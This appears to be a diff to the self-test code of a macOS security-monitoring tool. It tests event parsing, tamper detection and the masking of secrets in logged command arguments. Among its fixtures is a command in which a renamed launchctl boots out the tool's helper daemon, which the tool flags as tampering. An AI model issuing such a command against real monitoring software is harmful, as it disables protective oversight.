+    let seqLine = #"{"schema_version":1,"global_seq_num":18446744,"seq_num":3,"process":{}}"#
+    precondition(seqLine.withCString { seqNum($0, strlen($0)) } == 18446744 && #"{"seq_num":3}"#.withCString { seqNum($0, strlen($0)) } == nil,
+                 "macOS's event numbers are read, to see the events it dropped")
+    precondition(climbs(Proc(pid: 9, exe: "/bin/zsh", platform: true)) && climbs(Proc(pid: 9, exe: "/tmp/x"))
+                 && !climbs(Proc(pid: 9, exe: "/tmp/x", teamID: "ABCDE12345")) && !climbs(Proc(pid: 9, exe: "/usr/libexec/xpcproxy", platform: true))
+                 && !climbs(Proc(pid: 9, exe: "/tmp/zsh", platform: true)), "what started a caught tool is frozen too when it's a script or unsigned")
+    let priv = NSTemporaryDirectory() + "deadfall-private-\(getpid())"
+    FileManager.default.createFile(atPath: priv, contents: Data("x".utf8), attributes: [.posixPermissions: 0o644])
+    privatize(priv, uid: getuid() == 0 ? 501 : getuid())
+    let privMode = ((try? FileManager.default.attributesOfItem(atPath: priv))?[.posixPermissions] as? Int) ?? 0, privACL = hasACL(priv)
+    try? FileManager.default.removeItem(atPath: priv)
+    precondition(privMode == 0o600 && privACL, "the catch log is closed to every other account, and open to you")
     let wp = writeNeedles(r)
     let closeLine = #"{"event":{"close":{"modified":true,"target":{"path":"\#(home)/Documents/x"}}}}"#
     precondition(closeLine.withCString { interesting($0, strlen($0), wp.close) && interesting($0, strlen($0), wp.roots) })
@@ -2636,6 +3237,14 @@ func selftest() -> Never {
     precondition(ev(sh, bootout)?.rule == "tamper", "booting the helper out")
     precondition(ev(stranger, ["open": ["fflag": 0x602, "file": ["path": markerPath]]]) == nil && applyingGroups.isEmpty, "only root opens the window")
     precondition(ev(sh, ["open": ["fflag": 0x602, "file": ["path": markerPath]]]) == nil && applyingGroups[600] != nil)
+    _ = ev(proc("/bin/sh", pid: 620, platform: true, group: 620, euid: 0), ["open": ["fflag": 0x1, "file": ["path": markerPath]]])
+    _ = ev(proc("/private/tmp/sh", pid: 630, platform: true, group: 630, euid: 0), ["open": ["fflag": 0x602, "file": ["path": markerPath]]])
+    _ = ev(proc("/usr/bin/python3", pid: 640, platform: true, group: 640, euid: 0), ["close": ["modified": true, "target": ["path": markerPath]]])
+    precondition([620, 630, 640].allSatisfy { applyingGroups[Int32($0)] == nil },
+                 "only a root shell writing the marker opens the window: not reading it, a copied shell, or another program")
+    precondition(ev(proc("/tmp/x", pid: 651, group: 650), ["exec": ["target": proc("/tmp/lc", pid: 650, platform: true, signing: "com.apple.xpc.launchctl", group: 650, euid: 0),
+                                                                    "args": ["lc", "bootout", "system/local.deadfall.daemon"]]])?.rule == "tamper",
+                 "a renamed copy of launchctl stopping the helper")
     precondition(ev(sh, bootout) == nil && ev(proc("/usr/bin/install", platform: true, group: 600, euid: 0), ["unlink": ["target": ["path": helperPath]]]) == nil,
                  "applying settings, inside the window you opened")
     precondition(ev(sh, bootout, at: now.addingTimeInterval(121)) != nil, "the window closes")
@@ -2767,6 +3376,8 @@ func selftest() -> Never {
     let stored: [UInt8] = [3, 0, 0, 0] + Array("/bin/zsh".utf8) + [0, 0, 0, 0] + Array("zsh\0-c\0echo hi\0HOME=/Users/u\0SECRET=x\0".utf8)
     precondition(procArgs(stored) == ["zsh", "-c", "echo hi"] && procArgs([1, 0]) == [], "arguments are read, the environment isn't")
     // Secrets-looking values are masked; ordinary arguments are kept as they are
+    precondition(!masked(["dscl", "-u", "u", "-P", "hunter2", ".", "-read", "/Users/u"]).contains("hunter2")
+                 && !masked(["sh", "-c", "dscl -u u -P 'hunter 2' . -read /Users/u"]).joined().contains("hunter"), "the password dscl is handed")
     precondition(masked(["dscl", ".", "authonly", "u", "hunter2"]) == ["dscl", ".", "authonly", "u", "•••"], "the password dscl tests")
     let c = masked(["curl", "-u", "me:pw", "-H", "Authorization: Bearer abc.def", "https://a:b@x.example/p?token=abc&x=1", "--password", "pw2", "--api-key=k"])
     precondition(c == ["curl", "-u", "me:•••", "-H", "Authorization: Bearer •••", "https://a:•••@x.example/p?token=•••&x=1", "--password", "•••", "--api-key=•••"], "curl's secrets (\(c))")
